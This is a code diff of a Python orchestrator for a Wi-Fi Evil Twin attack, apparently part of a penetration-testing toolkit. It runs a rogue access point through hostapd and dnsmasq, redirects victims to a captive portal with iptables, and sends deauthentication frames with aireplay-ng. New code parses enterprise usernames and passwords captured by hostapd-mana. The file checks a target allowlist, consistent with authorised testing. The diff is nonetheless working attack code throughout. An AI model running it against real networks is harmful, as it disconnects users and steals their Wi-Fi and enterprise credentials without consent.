@@ -15,6 +15,7 @@ from __future__ import annotations
 import atexit
 import contextlib
 import ipaddress
+import json
 import logging
 import os
 import re
@@ -24,6 +25,7 @@ import sys
 import tempfile
 import threading
 import time
+from collections.abc import Callable
 from dataclasses import asdict
 from datetime import UTC, datetime
 from pathlib import Path
@@ -38,7 +40,12 @@ from ..errors import EvilTwinError
 from ..storage.evil_twin import EvilTwinStore
 from .configs import (
     interface_mode,
+    iptables_delete_args,
+    iptables_list_args,
     iptables_rule_args,
+    parse_iw_dev_phys,
+    parse_iw_supported_modes,
+    parse_mana_credentials,
     render_dnsmasq,
     render_hostapd,
 )
@@ -58,6 +65,7 @@ from .process import (
     open_log_window,
     run_tool,
     spawn_tool,
+    tail_log,
 )
 from .state import (
     EvilTwinEvent,
@@ -71,6 +79,30 @@ from .state import (
 logger = logging.getLogger(__name__)
 
 _BSSID_RE = re.compile(r"^(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$")
+_SESSION_STATE_FILE = "active_session.json"
+
+
+def _pid_alive(pid: int) -> bool:
+    """Return True when ``pid`` names a live process we can see."""
+
+    if pid <= 0:
+        return False
+    try:
+        os.kill(pid, 0)
+    except ProcessLookupError:
+        return False
+    except PermissionError:
+        return True
+    except OSError:
+        return False
+    return True
+
+
+def _secure_path(path: Path, mode: int) -> None:
+    """Best-effort tighten permissions on a session artifact."""
+
+    with contextlib.suppress(OSError):
+        path.chmod(mode)
 
 
 def _wireless_interfaces() -> list[tuple[str, bool]]:
@@ -119,41 +151,108 @@ def autodetect_interfaces(monitor: str, ap: str) -> tuple[str, str]:
     return monitor, ap
 
 
+def _is_wireless(interface: str) -> bool:
+    """Return whether ``interface`` exists and is a wireless adapter."""
+
+    if not interface:
+        return False
+    try:
+        return bool(interface_wireless_info(interface)["wireless"])
+    except OSError:  # pragma: no cover - interface disappeared mid-scan
+        return False
+
+
+def resolve_interfaces(
+    monitor: str,
+    ap: str,
+    *,
+    preferred: str = "",
+) -> tuple[str, str]:
+    """Fill missing Evil Twin roles, honouring the operator's saved adapter.
+
+    ``preferred`` is the adapter selected for capture (``capture.interface``).
+    It takes precedence over host enumeration so a USB adapter is not silently
+    replaced by the built-in radio. It is only used for the AP role when it is
+    not already serving as the monitor radio.
+    """
+
+    monitor = monitor.strip()
+    ap = ap.strip()
+    preferred = preferred.strip()
+    if not monitor and _is_wireless(preferred):
+        monitor = preferred
+    if not ap and preferred and preferred != monitor and _is_wireless(preferred):
+        ap = preferred
+    if not monitor or not ap:
+        detected_monitor, detected_ap = autodetect_interfaces(monitor, ap)
+        monitor = monitor or detected_monitor
+        ap = ap or detected_ap
+    return monitor, ap
+
+
 
 class IptablesManager:
     """Add and remove exactly the redirect rule owned by this session."""
 
-    def __init__(self, config: EvilTwinConfig, *, logger: logging.Logger | None = None) -> None:
+    def __init__(
+        self,
+        config: EvilTwinConfig,
+        *,
+        session_tag: str = "",
+        logger: logging.Logger | None = None,
+    ) -> None:
         self.config = config
+        self.session_tag = session_tag
         self.logger = logger or logging.getLogger(__name__)
         self.installed = False
+        self._installed_interface = ""
+        self._installed_ip = ""
+        self._installed_port = 0
+
+    def _args(
+        self,
+        action: str,
+        *,
+        ap_interface: str,
+        portal_ip: str,
+        portal_port: int,
+    ) -> list[str]:
+        return iptables_rule_args(
+            action,
+            ap_interface=ap_interface,
+            portal_ip=portal_ip,
+            portal_port=portal_port,
+            binary=self.config.iptables_binary,
+            comment=self.session_tag or None,
+        )
 
     def install(self, *, ap_interface: str, portal_ip: str, portal_port: int) -> None:
         check = run_tool(
-            iptables_rule_args(
+            self._args(
                 "-C",
                 ap_interface=ap_interface,
                 portal_ip=portal_ip,
                 portal_port=portal_port,
-                binary=self.config.iptables_binary,
             ),
             timeout=15,
             sudo=True,
         )
         if check.returncode != 0:
             run_tool(
-                iptables_rule_args(
+                self._args(
                     "-A",
                     ap_interface=ap_interface,
                     portal_ip=portal_ip,
                     portal_port=portal_port,
-                    binary=self.config.iptables_binary,
                 ),
                 timeout=15,
                 sudo=True,
                 check=True,
             )
         self.installed = True
+        self._installed_interface = ap_interface
+        self._installed_ip = portal_ip
+        self._installed_port = portal_port
         self.logger.info(
             "installed HTTP redirect on %s -> %s:%s", ap_interface, portal_ip, portal_port
         )
@@ -162,12 +261,11 @@ class IptablesManager:
         if not self.installed:
             return
         result = run_tool(
-            iptables_rule_args(
+            self._args(
                 "-D",
-                ap_interface=self.config.ap_interface,
-                portal_ip=self.config.portal.ip,
-                portal_port=self.config.portal.port,
-                binary=self.config.iptables_binary,
+                ap_interface=self._installed_interface or self.config.ap_interface,
+                portal_ip=self._installed_ip or self.config.portal.ip,
+                portal_port=self._installed_port or self.config.portal.port,
             ),
             timeout=15,
             sudo=True,
@@ -176,6 +274,35 @@ class IptablesManager:
             self.logger.warning("could not remove the iptables redirect rule")
         self.installed = False
         self.logger.info("removed HTTP redirect rule")
+
+    @classmethod
+    def remove_by_tag(
+        cls,
+        tag: str,
+        *,
+        binary: str = "iptables",
+        logger: logging.Logger | None = None,
+    ) -> bool:
+        """Remove every NAT rule carrying ``tag`` (used for stale sessions)."""
+
+        log = logger or logging.getLogger(__name__)
+        if not tag:
+            return False
+        listing = run_tool(iptables_list_args(binary=binary), timeout=15, sudo=True)
+        if listing.returncode != 0:
+            return False
+        removed = False
+        for line in (listing.stdout or "").splitlines():
+            if tag not in line:
+                continue
+            args = iptables_delete_args(line, binary=binary)
+            if args is None:
+                continue
+            result = run_tool(args, timeout=15, sudo=True)
+            if result.returncode == 0:
+                removed = True
+                log.info("removed stale iptables rule tagged %s", tag)
+        return removed
 
 
 class DeauthLoop:
@@ -190,6 +317,7 @@ class DeauthLoop:
         session_dir: Path,
         show_viewer: bool,
         logger: logging.Logger,
+        on_failure: Callable[[str], None] | None = None,
     ) -> None:
         self.config = config
         self.interface = interface
@@ -197,6 +325,7 @@ class DeauthLoop:
         self.session_dir = session_dir
         self.show_viewer = show_viewer
         self.logger = logger
+        self.on_failure = on_failure
         self._stop = threading.Event()
         self._thread: threading.Thread | None = None
         self._viewer: ToolProcess | None = None
@@ -229,12 +358,24 @@ class DeauthLoop:
                         process.wait(timeout=0.2)
                 finally:
                     process.stop()
+                code = process.process.returncode
+                if not self._stop.is_set() and code not in (0, None):
+                    detail = f"aireplay-ng exited with status {code}"
+                    recent = tail_log(log_path, lines=10)
+                    if recent:
+                        detail += f": {recent}"
+                    self.logger.error("deauth loop failed: %s", detail)
+                    if self.on_failure is not None:
+                        self.on_failure(detail)
+                    return
                 # count=0 means "deauth forever"; the process is killed above.
                 if self.config.deauth.count == 0:
                     break
                 self._stop.wait(self.config.deauth.interval_seconds)
         except EvilTwinError as exc:
             self.logger.error("deauth loop failed: %s", exc)
+            if self.on_failure is not None:
+                self.on_failure(str(exc))
         finally:
             if self._viewer is not None:
                 self._viewer.stop()
@@ -282,7 +423,10 @@ class EvilTwinOrchestrator:
         self._nm_previous: str | None = None
         self._dhcp_seen = False
         self._client_seen = False
+        self._portal_hit = False
         self._redirect_installed = False
+        self._session_tag = ""
+        self._active_state_path: Path | None = None
         self._watchers: list[threading.Thread] = []
         self._pmkid_path: Path | None = None
         self._credout_path: Path | None = None
@@ -315,7 +459,11 @@ class EvilTwinOrchestrator:
         monitor = (updates.get("monitor_interface") or self.config.monitor_interface).strip()
         ap = (updates.get("ap_interface") or self.config.ap_interface).strip()
         if not monitor or not ap:
-            detected_monitor, detected_ap = autodetect_interfaces(monitor, ap)
+            detected_monitor, detected_ap = resolve_interfaces(
+                monitor,
+                ap,
+                preferred=self.app_config.capture.interface,
+            )
             if not monitor and detected_monitor:
                 updates["monitor_interface"] = detected_monitor
             if not ap and detected_ap:
@@ -348,7 +496,54 @@ class EvilTwinOrchestrator:
             return None
         return interface_mode((result.stdout or "") + (result.stderr or ""))
 
-    def _interface_issues(self, config: EvilTwinConfig) -> list[str]:
+    def _iw_list(self, config: EvilTwinConfig) -> str | None:
+        binary = find_tool(config.iw_binary) or config.iw_binary
+        try:
+            result = run_tool([binary, "list"], timeout=15)
+        except EvilTwinError:
+            self.logger.debug("iw list failed", exc_info=True)
+            return None
+        if result.returncode != 0:
+            return None
+        return (result.stdout or "") + (result.stderr or "")
+
+    def _radio_issues(self, config: EvilTwinConfig) -> list[str]:
+        """Hardware capabilities that only ``iw`` can report."""
+
+        issues: list[str] = []
+        monitor = config.monitor_interface.strip()
+        ap = config.ap_interface.strip()
+        listing = self._iw_list(config)
+        if listing is not None:
+            modes = parse_iw_supported_modes(listing)
+            if modes and "ap" not in modes:
+                issues.append(
+                    "the wireless hardware does not advertise AP mode in `iw list`"
+                )
+            if modes and "monitor" not in modes:
+                issues.append(
+                    "the wireless hardware does not advertise monitor mode in `iw list`"
+                )
+        binary = find_tool(config.iw_binary) or config.iw_binary
+        try:
+            devices = run_tool([binary, "dev"], timeout=10)
+        except EvilTwinError:
+            devices = None
+        if devices is not None and devices.returncode == 0:
+            phys = parse_iw_dev_phys((devices.stdout or "") + (devices.stderr or ""))
+            monitor_phy = phys.get(monitor)
+            ap_phy = phys.get(ap)
+            if monitor_phy is not None and ap_phy is not None and monitor_phy == ap_phy:
+                issues.append(
+                    f"monitor and AP interfaces share phy#{monitor_phy}; "
+                    "one radio cannot do monitor and AP at the same time — "
+                    "use two physical adapters"
+                )
+        return issues
+
+    def _interface_issues(
+        self, config: EvilTwinConfig, *, probe: bool = True
+    ) -> list[str]:
         issues: list[str] = []
         monitor = config.monitor_interface.strip()
         ap = config.ap_interface.strip()
@@ -366,6 +561,9 @@ class EvilTwinOrchestrator:
         for label, interface in (("monitor", monitor), ("ap", ap)):
             if interface and present and interface not in present:
                 issues.append(f"{label} interface {interface!r} does not exist")
+
+        if not probe:
+            return issues
 
         monitor_present = bool(monitor) and (not present or monitor in present)
         if monitor_present:
@@ -390,6 +588,8 @@ class EvilTwinOrchestrator:
                 issues.append(
                     f"AP interface {ap!r} is in {mode!r} mode; expected managed or AP"
                 )
+        if monitor_present or ap_present:
+            issues.extend(self._radio_issues(config))
         return issues
 
     def _tool_issues(self, config: EvilTwinConfig) -> list[str]:
@@ -464,61 +664,85 @@ class EvilTwinOrchestrator:
             8 <= len(config.hostapd.wpa_passphrase) <= 63
         ):
             issues.append("hostapd.wpa_passphrase must be 8-63 characters")
+        if len(config.hostapd.country_code) != 2:
+            issues.append("hostapd.country_code must be a two-letter regulatory code")
+        if config.portal.port > 1024 and config.portal.port != 80:
+            self.logger.debug(
+                "portal port %s is non-standard; clients may not follow the redirect",
+                config.portal.port,
+            )
         return issues
 
-    def _privilege_issues(self) -> list[str]:
+    def _privilege_issues(self, *, probe: bool = True) -> list[str]:
         if sys.platform != "linux":
             return ["Evil Twin orchestration is supported on Linux only"]
         if os.geteuid() == 0:
             return []
+        if not probe:
+            return []
         if sys.stdin.isatty():
             return []
         try:
-            probe = run_tool(["sudo", "-n", "true"], timeout=5)
+            result = run_tool(["sudo", "-n", "true"], timeout=5)
         except EvilTwinError:
             return ["run as root or grant passwordless sudo for the tool wrappers"]
-        if probe.returncode != 0:
+        if result.returncode != 0:
             return ["run as root or grant passwordless sudo for the tool wrappers"]
         return []
 
-    def validate(self) -> list[str]:
-        """Return preflight problems; an empty list means the session can start."""
+    def validate(self, *, probe: bool = False) -> list[str]:
+        """Return preflight problems.
+
+        ``probe=False`` performs only offline checks (config, interface
+        existence, and tool lookups). ``probe=True`` additionally runs ``iw``
+        and ``sudo -n`` to verify adapter modes, radio capabilities, and
+        privileges. ``run()`` always probes; ``dry_run()`` only probes when the
+        operator asks for it.
+        """
 
         config = self._effective_config()
         issues: list[str] = []
-        issues.extend(self._interface_issues(config))
+        issues.extend(self._interface_issues(config, probe=probe))
         issues.extend(self._tool_issues(config))
         issues.extend(self._target_issues(config))
-        issues.extend(self._privilege_issues())
+        issues.extend(self._privilege_issues(probe=probe))
         return issues
 
-    def dry_run(self) -> EvilTwinResult:
-        """Validate config, both interfaces, and tools without spawning anything."""
+    def dry_run(self, *, probe: bool = False) -> EvilTwinResult:
+        """Validate offline by default; ``probe=True`` also checks hardware."""
 
-        issues = self.validate()
+        issues = self.validate(probe=probe)
         if issues:
             return EvilTwinResult(
                 state=EvilTwinState.IDLE,
                 message="dry run found blocking issues",
                 issues=tuple(issues),
             )
+        suffix = "" if probe else " (offline checks only)"
         return EvilTwinResult(
             state=EvilTwinState.IDLE,
-            message="dry run passed; no tool was spawned",
+            message=f"dry run passed; no tool was spawned{suffix}",
         )
 
     # -- public run --------------------------------------------------------
     def run(self) -> EvilTwinResult:
         """Run a full session, always cleaning up before returning or raising."""
 
-        issues = self.validate()
+        issues = self.validate(probe=True)
         if issues:
             raise EvilTwinError("Evil Twin preflight failed: " + "; ".join(issues))
 
         self._effective = self._effective_config()
+        self._cleanup_stale_session(self._effective)
         self._session_dir = self._create_session_dir(self._effective)
+        self._session_tag = f"netaresenal-{self._session_dir.name}-{os.getpid()}"
         self._tempdir = tempfile.TemporaryDirectory(prefix="netaresenal-evil-twin-")
-        self._iptables = IptablesManager(self._effective, logger=self.logger)
+        self._iptables = IptablesManager(
+            self._effective,
+            session_tag=self._session_tag,
+            logger=self.logger,
+        )
+        self._write_active_session(self._effective)
         self._started = True
         self._record(
             "session_start",
@@ -577,6 +801,7 @@ class EvilTwinOrchestrator:
                 config,
                 monitor_interface=config.monitor_interface,
                 session_dir=self._session_dir,
+                target_bssid=target.bssid,
                 logger=self.logger,
                 show_viewer=self._show_xterm(config),
                 stop_event=self._stop,
@@ -631,6 +856,7 @@ class EvilTwinOrchestrator:
         )
         self._redirect_installed = True
         self._safe_emit(EvilTwinEvent.REDIRECT_INSTALLED)
+        self._maybe_portal_ready()
 
         self._safe_emit(EvilTwinEvent.START_DEAUTH)
         if target.bssid:
@@ -641,6 +867,9 @@ class EvilTwinOrchestrator:
                 session_dir=self._session_dir,
                 show_viewer=self._show_xterm(config),
                 logger=self.logger,
+                on_failure=lambda detail: self._safe_emit(
+                    EvilTwinEvent.PROCESS_EXITED, detail=detail
+                ),
             )
             self._deauth.start()
         else:
@@ -770,6 +999,7 @@ class EvilTwinOrchestrator:
             ),
             encoding="utf-8",
         )
+        _secure_path(config_path, 0o600)
         log_path = self._session_dir / "hostapd.log"
         binary = find_tool(config.hostapd_binary()) or config.hostapd_binary()
         process = spawn_tool([binary, str(config_path)], log_path=log_path, sudo=True)
@@ -788,6 +1018,7 @@ class EvilTwinOrchestrator:
             render_dnsmasq(config, interface=config.ap_interface),
             encoding="utf-8",
         )
+        _secure_path(config_path, 0o600)
         log_path = self._session_dir / "dnsmasq.log"
         binary = find_tool(config.dnsmasq_binary) or config.dnsmasq_binary
         process = spawn_tool(
@@ -802,7 +1033,11 @@ class EvilTwinOrchestrator:
         self.logger.info("dnsmasq started from %s", config_path)
 
     def _start_portal(self, config: EvilTwinConfig) -> None:
-        portal = PortalServer(config, logger=self.logger)
+        portal = PortalServer(
+            config,
+            logger=self.logger,
+            on_first_hit=self._on_portal_hit,
+        )
         portal.start()
         self._portal = portal
 
@@ -833,9 +1068,13 @@ class EvilTwinOrchestrator:
                 if not process.is_alive():
                     code = process.process.returncode
                     if not self._cleanup_done:
+                        detail = f"{label} exited unexpectedly with status {code}"
+                        recent = tail_log(process.log_path, lines=10)
+                        if recent:
+                            detail += f": {recent}"
                         self._safe_emit(
                             EvilTwinEvent.PROCESS_EXITED,
-                            detail=f"{label} exited unexpectedly with status {code}",
+                            detail=detail,
                         )
                     return
                 process.wait(timeout=0.2)
@@ -866,21 +1105,32 @@ class EvilTwinOrchestrator:
             self._safe_emit(EvilTwinEvent.DHCP_LEASED, detail=line)
             self._maybe_portal_ready()
 
-    def _maybe_portal_ready(self) -> None:
-        """Advance to PORTAL_ACTIVE only after DHCP and the redirect exist."""
+    def _on_portal_hit(self) -> None:
+        self.logger.info("captive portal received its first client request")
+        self._portal_hit = True
+        self._maybe_portal_ready()
 
-        if not (self._dhcp_seen and self._redirect_installed):
+    def _maybe_portal_ready(self) -> None:
+        """Advance to PORTAL_ACTIVE once a client is present and redirected.
+
+        A DHCPACK is the strongest signal, but clients with static addresses
+        (or an OS that probes immediately) may never trigger one. The first
+        HTTP hit from the portal is therefore an equally valid readiness signal.
+        """
+
+        if not ((self._dhcp_seen or self._portal_hit) and self._redirect_installed):
             return
         if self.machine.state is not EvilTwinState.CLIENT_ASSOC:
             return
-        self._safe_emit(EvilTwinEvent.DHCP_LEASED, detail="DHCP lease confirmed")
+        detail = "DHCP lease confirmed" if self._dhcp_seen else "portal request observed"
+        self._safe_emit(EvilTwinEvent.DHCP_LEASED, detail=detail)
         self._safe_emit(
             EvilTwinEvent.REDIRECT_INSTALLED,
             detail="HTTP redirect confirmed",
         )
         self._safe_emit(
             EvilTwinEvent.PORTAL_READY,
-            detail="DHCPACK and redirect installed",
+            detail=detail,
         )
 
     # -- credentials -------------------------------------------------------
@@ -937,6 +1187,50 @@ class EvilTwinOrchestrator:
                 credential.client,
             )
 
+    def _collect_enterprise_credentials(self, config: EvilTwinConfig) -> None:
+        """Parse ``hostapd-mana`` credential output into structured records."""
+
+        path = self._credout_path
+        if path is None or not path.exists():
+            return
+        _secure_path(path, 0o600)
+        try:
+            text = path.read_text(encoding="utf-8", errors="replace")
+        except OSError:
+            self.logger.debug("could not read mana_credout %s", path, exc_info=True)
+            return
+        entries = parse_mana_credentials(text)
+        for username, password in entries:
+            credential = Credential(
+                username=username,
+                password=password,
+                client="hostapd-mana",
+            )
+            self._captured.append(credential)
+            self._record(
+                "enterprise_credential",
+                credential.to_record(reveal=config.log_credentials),
+            )
+            if config.log_credentials:
+                self.logger.debug(
+                    "captured enterprise credential: user=%r password=%r",
+                    username,
+                    password,
+                )
+            else:
+                self.logger.info(
+                    "captured enterprise credential for %r (redacted)",
+                    username or "unknown identity",
+                )
+        if entries and self.machine.state in {
+            EvilTwinState.PORTAL_ACTIVE,
+            EvilTwinState.CRED_CAPTURED,
+        }:
+            self._safe_emit(
+                EvilTwinEvent.CREDENTIAL_RECEIVED,
+                detail=f"{len(entries)} enterprise credential(s) from hostapd-mana",
+            )
+
     # -- state helpers -----------------------------------------------------
     def _emit(self, event: EvilTwinEvent, *, detail: str = "") -> None:
         previous = self.machine.state
@@ -987,7 +1281,94 @@ class EvilTwinOrchestrator:
         stamp = datetime.now(UTC).strftime("%Y%m%d_%H%M%S_%f")
         directory = Path(config.output_dir).expanduser() / f"session_{stamp}"
         directory.mkdir(parents=True, exist_ok=True)
+        _secure_path(directory, 0o700)
         return directory
+
+    def _session_state_path(self, config: EvilTwinConfig) -> Path:
+        return Path(config.output_dir).expanduser() / _SESSION_STATE_FILE
+
+    def _write_active_session(self, config: EvilTwinConfig) -> None:
+        """Persist enough state to clean up if this process is SIGKILLed."""
+
+        path = self._session_state_path(config)
+        payload = {
+            "pid": os.getpid(),
+            "session_tag": self._session_tag,
+            "session_dir": str(self._session_dir or ""),
+            "monitor_interface": config.monitor_interface,
+            "ap_interface": config.ap_interface,
+            "portal_ip": config.portal.ip,
+            "portal_netmask": config.portal.netmask,
+            "started_at": datetime.now(UTC).isoformat(),
+        }
+        try:
+            path.parent.mkdir(parents=True, exist_ok=True)
+            path.write_text(json.dumps(payload), encoding="utf-8")
+            _secure_path(path, 0o600)
+        except OSError:
+            self.logger.debug("could not write the active session state file", exc_info=True)
+            return
+        self._active_state_path = path
+
+    def _clear_active_session(self) -> None:
+        path = self._active_state_path
+        self._active_state_path = None
+        if path is not None:
+            with contextlib.suppress(OSError):
+                path.unlink()
+
+    def _cleanup_stale_session(self, config: EvilTwinConfig) -> None:
+        """Remove rules/addresses left behind by a killed session."""
+
+        path = self._session_state_path(config)
+        if not path.exists():
+            return
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except (OSError, ValueError):
+            data = {}
+        if not isinstance(data, dict):
+            data = {}
+        pid = int(data.get("pid") or 0)
+        tag = str(data.get("session_tag") or "")
+        if _pid_alive(pid):
+            self.logger.warning(
+                "another Evil Twin session (pid %s) is still active; "
+                "leaving its rules and interfaces untouched",
+                pid,
+            )
+            return
+
+        self.logger.warning(
+            "found stale Evil Twin session state from pid %s; cleaning up", pid
+        )
+        if tag:
+            with contextlib.suppress(Exception):
+                IptablesManager.remove_by_tag(
+                    tag,
+                    binary=config.iptables_binary,
+                    logger=self.logger,
+                )
+        ap_interface = str(data.get("ap_interface") or "")
+        portal_ip = str(data.get("portal_ip") or "")
+        netmask = data.get("portal_netmask")
+        if ap_interface and portal_ip and isinstance(netmask, int):
+            ip_binary = find_tool(config.ip_binary) or config.ip_binary
+            with contextlib.suppress(Exception):
+                run_tool(
+                    [
+                        ip_binary,
+                        "addr",
+                        "del",
+                        f"{portal_ip}/{netmask}",
+                        "dev",
+                        ap_interface,
+                    ],
+                    timeout=10,
+                    sudo=True,
+                )
+        with contextlib.suppress(OSError):
+            path.unlink()
 
     def _warn_if_not_allowlisted(self, config: EvilTwinConfig, target: TargetAP) -> None:
         allow_bssids = {value.strip().lower() for value in config.allowlist.bssids if value.strip()}
@@ -1087,10 +1468,15 @@ class EvilTwinOrchestrator:
                 "enterprise_credentials",
                 {"path": str(self._credout_path)},
             )
+            if self._effective is not None:
+                self._collect_enterprise_credentials(self._effective)
         if self._tempdir is not None:
             with contextlib.suppress(Exception):
                 self._tempdir.cleanup()
             self._tempdir = None
+        if self._session_dir is not None:
+            _secure_path(self._session_dir, 0o700)
+        self._clear_active_session()
 
         if self._started:
             self._record(
